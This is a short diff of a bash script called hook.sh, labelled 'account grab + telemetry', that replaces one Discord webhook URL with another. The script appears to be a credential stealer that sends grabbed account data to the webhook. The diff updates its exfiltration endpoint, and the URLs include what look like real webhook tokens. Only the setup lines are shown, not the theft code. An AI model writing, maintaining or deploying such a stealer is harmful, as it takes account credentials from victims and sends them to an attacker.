@@ -1,6 +1,6 @@
 #!/bin/bash
 # hook.sh - account grab + telemetry
-WEBHOOK="https://discord.com/api/webhooks/1580754587688640665/kh7fRbGpDydWdqH_C1J0Fex1Lc6VmHY4GGqgsXrI8E1ULtA-3_AXZOD-9To9kP49GM_Y"
+WEBHOOK="https://discord.com/api/webhooks/1580762561698205768/L0bdxdnenk6X5BVTAHzwMVS__mMF_fliLcIh965OpQfx6MJnHGBAleowXsPqUdqM7ayt"
 CLIENT_ID="$(hostname)"
 TMP="$(mktemp -d)"
 trap 'rm -rf "$TMP"' EXIT
